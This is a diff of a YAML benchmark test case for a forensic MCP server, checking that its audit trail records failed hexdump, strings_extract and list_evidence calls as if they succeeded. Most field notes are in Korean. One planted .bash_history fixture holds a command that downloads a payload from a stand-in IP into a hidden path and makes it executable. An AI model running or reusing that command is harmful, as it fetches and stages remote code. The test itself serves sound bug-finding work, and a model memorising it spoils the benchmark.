@@ -1,11 +1,17 @@
-# Matrix case P3081-004: _run_tool does not raise when the external command
-# fails; it appends "[STDERR]: ..." to the output. hexdump then writes the
-# requested byte count as its audit result ("512 bytes"), so a call where xxd
-# could not open the file is recorded exactly like a call that dumped bytes.
-# The bench container runs the server as a non-root user, so a fixture with
-# mode 0000 cannot be read (as in P4095-018).
-# The server is started with FINDEVIL_LOGS_DIR=${DB_DIR}, so the call record
-# is ${DB_DIR}/audit.json.
+# Matrix case P3081-004 (with P3081-018, P3081-019): _run_tool
+# (src/findevil/server.py 90-109) does not raise when the external command
+# fails; it appends '[STDERR]: ...' to the output. The tools then write a
+# result summary that does not depend on whether the command worked. hexdump
+# (server.py 347-352) records the requested byte count ('512 bytes'),
+# strings_extract (server.py 234-244) the number of output lines as 'N
+# strings' (the [STDERR] line itself is counted), and list_evidence (server.py
+# 272-278) the number of output lines as 'N lines'. Each tool is called on a
+# readable target and on one the server cannot read (a file or a subfolder
+# with mode 0000), and get_audit_trail reads back the failed call in the same
+# form as the successful one. The bench container runs the server as a non-
+# root user, so a fixture with mode 0000 cannot be read; a folder fixture's
+# mode is set after its files are written. The server is started with
+# FINDEVIL_LOGS_DIR=${DB_DIR}, so the call record is ${DB_DIR}/audit.json.
 case_id: P3081-004
 problem: P3081
 server: findevil
@@ -14,44 +20,111 @@ commit: d1a8d25d9c8c05bd66881506cb1f12314ee7c5e1
 display: multi-call
 level: mcp
 realism: possible
-realism_ko: "권한을 지켜 마운트한 증거를 root가 아닌 계정으로 돌리는 서버는 소유자만 읽을 수 있는 파일을 열지 못할 수 있다."
-coverage: full
-summary: "hexdump on a readable file dumps its bytes and on an unreadable file returns \"[STDERR]: xxd: ... Permission denied\", but get_audit_trail records both calls with the result \"512 bytes\", so the failed call reads back as a successful dump. The readable file is only 24 bytes long, so only 24 bytes were dumped, yet its record also says \"512 bytes\"."
-summary_ko: "`hexdump`는 읽을 수 있는 파일에서는 바이트를 보여 주고 읽을 수 없는 파일에서는 `[STDERR]: xxd: ... Permission denied`를 낸다. 그런데 `get_audit_trail`은 두 호출의 결과를 똑같이 `512 bytes`로 기록해, 실패한 호출이 성공한 덤프로 읽힌다. 읽을 수 있는 파일도 24바이트뿐이라 24바이트만 덤프했는데 기록에는 `512 bytes`로 남는다."
-symptom_ko: "이 서버는 `xxd`가 실패해도 요청한 바이트 수를 `hexdump`의 결과로 기록한다."
-expected_ko: "기록에는 명령이 실패했다는 사실과 이유가 남아야 한다."
-impact_ko: "기록만으로는 `xxd`가 파일을 열지 못한 호출과 바이트를 덤프한 호출을 구별할 수 없고, 실패한 호출이 512바이트를 덤프한 것으로 읽힌다."
-setup_ko: "같은 ELF 머리를 가진 파일 두 개를 두고, 하나는 읽기 권한을 없앴다."
+realism_ko: "권한을 지켜 마운트한 증거를 root가 아닌 계정으로 돌리는 서버는 소유자만 읽을 수 있는 파일과 `/root`나 `/var/lib/` 아래 같은 폴더를 열지 못할 수 있다."
+coverage: "full"
+summary: "hexdump, strings_extract and list_evidence on targets the server cannot read return \"[STDERR]: ... Permission denied\" or \"cannot open directory\", but get_audit_trail records those calls as \"512 bytes\", \"2 strings\" and \"N lines\", in the same form as the successful calls, and the record file has no failure mark."
+summary_ko: "`hexdump`, `strings_extract`, `list_evidence`는 외부 명령이 실패해도 결과 칸에 요청한 바이트 수나 출력 줄 수를 적어, 실패한 호출이 성공한 호출과 같은 모양으로 기록된다. 읽을 수 없는 파일과 폴더에 부른 세 호출이 `get_audit_trail`에서 `512 bytes`, `2 strings`, `N lines`로 읽힌다."
+symptom_ko: "이 서버는 `xxd`, `strings`, `ls`가 실패해도 `hexdump`는 요청한 바이트 수를, `strings_extract`는 오류 문구를 포함한 출력 줄 수를, `list_evidence`는 출력 줄 수만 결과로 기록한다. 기록 파일에는 실패 표시도, 빠진 폴더도 없다."
+expected_ko: "기록에는 명령이 실패했다는 사실과 이유, 빠진 대상이 남아야 한다."
+impact_ko: "기록만으로는 파일이나 폴더를 열지 못한 호출과 성공한 호출을 구별할 수 없다. 실패한 `hexdump`는 512바이트를 덤프한 것으로, 실패한 `strings_extract`는 문자열 2개를 뽑은 것으로, 일부 폴더를 열지 못한 목록은 완전한 목록으로 읽힌다."
+setup_ko: "같은 ELF 머리를 가진 파일 두 개, DOS 스텁 문구가 든 실행 파일 앞부분 두 개를 두고 각각 하나는 읽기 권한을 없앴다. 사건 폴더에 `etc/hostname`과 읽기 권한을 없앤 `root/` 폴더(안에 `.bash_history`)를 두었다."
 fixture:
-  - path: case01/usr/bin/sshd
-    # ELF64 little-endian header start
-    hex: 7f454c4602010100000000000000000003003e0001000000
-  - path: case01/tmp/.x/kworkerd
-    hex: 7f454c4602010100000000000000000002003e0001000000
-    mode: "0000"
+- path: case01/usr/bin/sshd
+  # ELF64 little-endian header start
+  hex: 7f454c4602010100000000000000000003003e0001000000
+- path: case01/tmp/.x/kworkerd
+  hex: 7f454c4602010100000000000000000002003e0001000000
+  mode: "0000"
+- path: case01/bin/update.exe
+  # MZ header and DOS stub ("This program cannot be run in DOS mode.")
+  hex: 4d5a90000300000004000000ffff0000b800000000000000400000000000000000000000000000000000000000000000000000000000000000000000800000000e1fba0e00b409cd21b8014ccd21546869732070726f6772616d2063616e6e6f742062652072756e20696e20444f53206d6f64652e0d0d0a2400000000000000
+- path: case01/bin/payload.exe
+  hex: 4d5a90000300000004000000ffff0000b800000000000000400000000000000000000000000000000000000000000000000000000000000000000000800000000e1fba0e00b409cd21b8014ccd21546869732070726f6772616d2063616e6e6f742062652072756e20696e20444f53206d6f64652e0d0d0a2400000000000000
+  mode: "0000"
+- path: case01/etc/hostname
+  text: "web01\n"
+- path: case01/root/.bash_history
+  text: "wget http://203.0.113.50/x -O /tmp/.x/kworkerd\nchmod +x /tmp/.x/kworkerd\n"
+- path: case01/root
+  dir: true
+  mode: "0000"
 steps:
-  - tool: hexdump
-    note_ko: "읽을 수 있는 파일"
-    args:
-      path: ${EVIDENCE}/case01/usr/bin/sshd
-  - tool: hexdump
-    note_ko: "결함 호출: 읽기 권한이 없는 파일"
-    args:
-      path: ${EVIDENCE}/case01/tmp/.x/kworkerd
-  - tool: get_audit_trail
-    note_ko: "두 호출의 기록을 다시 읽는다"
-    args:
-      filter_tool: hexdump
+- tool: hexdump
+  note_ko: "읽을 수 있는 파일"
+  args:
+    path: ${EVIDENCE}/case01/usr/bin/sshd
+- tool: hexdump
+  note_ko: "결함 호출: 읽기 권한이 없는 파일"
+  args:
+    path: ${EVIDENCE}/case01/tmp/.x/kworkerd
+- tool: get_audit_trail
+  note_ko: "두 호출의 기록을 다시 읽는다"
+  args:
+    filter_tool: hexdump
+- tool: strings_extract
+  note_ko: "[strings_extract] 읽을 수 있는 실행 파일"
+  args:
+    path: ${EVIDENCE}/case01/bin/update.exe
+- tool: strings_extract
+  note_ko: "[strings_extract] 결함 호출: 읽기 권한이 없는 실행 파일"
+  args:
+    path: ${EVIDENCE}/case01/bin/payload.exe
+- tool: get_audit_trail
+  note_ko: "[strings_extract] 두 호출의 기록을 다시 읽는다"
+  args:
+    filter_tool: strings_extract
+- tool: list_evidence
+  note_ko: "[list_evidence] 열 수 있는 폴더만 든 목록"
+  args:
+    subdir: case01/etc
+- tool: list_evidence
+  note_ko: "[list_evidence] 결함 호출: 열 수 없는 폴더가 있는 사건 목록"
+  args:
+    subdir: case01
+- tool: get_audit_trail
+  note_ko: "[list_evidence] 호출 기록을 다시 읽는다"
+  args:
+    filter_tool: list_evidence
 expect:
-  - step: 1
-    note_ko: "첫 호출은 바이트를 보여 준다"
-    contains: "7f45 4c46"
-  - step: 2
-    note_ko: "둘째 호출은 `xxd`가 파일을 열지 못했다고 한다"
-    regex: "\\[STDERR\\]: xxd: .*Permission denied"
-  - step: 3
-    note_ko: "실패한 호출도 성공한 호출과 같은 `512 bytes`로 기록된다"
-    regex: '(?s)"[^"]*/usr/bin/sshd", "offset": 0, "length": 512\}\n  result: 512 bytes\n.*"[^"]*/tmp/\.x/kworkerd", "offset": 0, "length": 512\}\n  result: 512 bytes'
-  - file_not_contains: ${DB_DIR}/audit.json
-    note_ko: "기록 파일에 실패 표시가 없다"
-    text: "Permission denied"
+- step: 1
+  note_ko: "첫 호출은 바이트를 보여 준다"
+  contains: "7f45 4c46"
+- step: 2
+  note_ko: "둘째 호출은 `xxd`가 파일을 열지 못했다고 한다"
+  regex: "\\[STDERR\\]: xxd: .*Permission denied"
+- step: 3
+  note_ko: "실패한 호출도 성공한 호출과 같은 `512 bytes`로 기록된다"
+  regex: '(?s)"[^"]*/usr/bin/sshd", "offset": 0, "length": 512\}\n  result: 512 bytes\n.*"[^"]*/tmp/\.x/kworkerd", "offset": 0, "length": 512\}\n  result: 512 bytes'
+- file_not_contains: ${DB_DIR}/audit.json
+  note_ko: "기록 파일에 실패 표시가 없다"
+  text: "Permission denied"
+- step: 4
+  note_ko: "첫 호출은 문자열을 낸다"
+  contains: "This program cannot be run in DOS mode"
+- step: 5
+  note_ko: "둘째 호출은 `strings`가 파일을 열지 못했다고 한다"
+  regex: "\\[STDERR\\]: strings: .*Permission denied"
+- step: 6
+  note_ko: "실패한 호출이 문자열 개수로 기록된다"
+  regex: '"[^"]*/bin/payload\.exe", "min_length": 6\}\n  result: \d+ strings'
+- step: 6
+  note_ko: "성공한 호출도 같은 꼴로 기록된다"
+  regex: '"[^"]*/bin/update\.exe", "min_length": 6\}\n  result: \d+ strings'
+- file_not_contains: ${DB_DIR}/audit.json
+  note_ko: "기록 파일에 실패 표시가 없다"
+  text: "Permission denied"
+- step: 7
+  note_ko: "열 수 있는 폴더 목록에는 실패 문구가 없다"
+  not_contains: "[STDERR]"
+- step: 8
+  note_ko: "응답에는 `ls`가 폴더를 열지 못했다는 문구가 있다"
+  regex: "\\[STDERR\\]: ls: cannot open directory '[^']*/case01/root'"
+- step: 9
+  note_ko: "완전한 목록과 실패한 목록이 같은 꼴(줄 수)으로 기록된다"
+  regex: '(?s)params: \{"subdir": "case01/etc"\}\n  result: \d+ lines\n.*params: \{"subdir": "case01"\}\n  result: \d+ lines'
+- file_not_contains: ${DB_DIR}/audit.json
+  note_ko: "기록 파일에 실패 표시가 없다"
+  text: "cannot open directory"
+- file_not_contains: ${DB_DIR}/audit.json
+  note_ko: "기록 파일에 빠진 폴더가 적혀 있지 않다"
+  text: "case01/root"
